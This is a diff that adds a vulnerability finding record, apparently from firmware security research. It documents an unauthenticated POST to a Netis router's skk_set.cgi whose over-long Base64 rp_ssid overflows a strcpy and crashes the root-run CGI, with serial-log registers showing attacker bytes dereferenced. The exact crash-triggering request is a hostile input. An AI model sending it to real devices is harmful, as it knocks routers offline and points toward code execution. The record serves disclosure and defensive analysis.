@@ -1,0 +1,31 @@
+FIND-0009 dynamic evidence (stage 1, step 1) — over-long SSID write causes attacker-controlled
+value to be dereferenced as a pointer
+Environment: fw106 QEMU system emulation (original netis.cgi)
+Trigger: unauthenticated POST /cgi-bin/skk_set.cgi
+         body: wl_base_set=1&wl_idx=0&wlanMode=20&rp_ssid=<Base64(250 x 'S')>
+Source: guest serial console (serial.log, round2c run, VM running ~92 s)
+NOTE: transcribed excerpt from a truncated serial log, not a verbatim full capture.
+
+======================================================================
+E1 — SIGSEGV: attacker data (0x53535353 = "SSSS") treated as a pointer
+======================================================================
+[   92.737599] $20   : 00420000 00000005 00420000 00423b5c
+[   92.738020] $24   : 53535353 76f723b0          <- payload bytes "SSSS" in the register
+[   92.738423] $28   : 00443ec0 7fa211b0 7fa211b0 00412e40
+[   92.739265] epc   : 00405148 0x405148        <- inside FUN_00405124 (parameter getter)
+[   92.739539] ra    : 00412e40 0x412e40        <- return site inside FUN_00412844 (wl_base_set)
+[   92.740424] BadVA : 53535353                <- dereferenced address = 4 attacker bytes
+[   92.740994] firmadyne: do_exit[PID: 119 (netis.cgi)]: code:11
+
+Interpretation:
+1. The Base64-decoded rp_ssid (250 bytes of 'S') is copied into the MIB by strcpy and, in the
+   same operation, overflows the handler's stack frame / parameter-list pointer.
+2. The handler then calls the parameter getter with a corrupted argument, and the getter
+   dereferences 0x53535353 — four bytes of the payload — as an address.
+3. do_exit code:11 confirms the root CGI died on SIGSEGV. The web stack runs as root.
+
+======================================================================
+E2 — boundary comparison
+======================================================================
+A short rp_ssid returns ["SUCCESS"] and the CGI exits normally. The crash requires the decoded
+value to exceed the staging buffer, consistent with the unguarded strcpy on the MIB write path.
